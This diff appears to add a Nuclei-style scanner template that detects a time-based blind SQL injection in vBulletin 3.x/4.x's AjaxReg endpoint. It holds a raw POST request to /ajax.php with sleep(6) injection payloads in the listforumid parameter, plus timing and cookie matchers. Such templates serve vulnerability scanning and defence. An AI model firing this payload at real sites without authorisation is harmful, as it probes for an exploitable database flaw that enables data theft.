@@ -1,0 +1,40 @@
+id: vbulletin-ajaxreg-sqli
+name: vBulletin 3.x / 4.x AjaxReg - SQL Injection
+author: mastercho
+severity: critical
+description: vBulletin versions 3.x and 4.x suffer from an AjaxReg remote blind SQL injection vulnerability.
+tags:
+- time-based-sqli
+- packetstorm
+- vbulletin
+- ajaxreg
+- sqli
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/118703/vBulletin-3.x-4.x-AjaxReg-SQL-Injection.html
+info:
+  cwe-id: CWE-89
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /ajax.php?do=inforum&listforumid=(select(0)from(select(sleep(6)))v)/*''%2B(select(0)from(select(sleep(6)))v)%2B''"%2B(select(0)from(select(sleep(6)))v)%2B"*/&result=10 HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    undefined&s=&securitytoken=guest'
+  redirects: true
+  max-redirects: 3
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=6
+    - status_code == 200
+    - contains_any(header, "bb_lastvisit", "bb_sessionhash")
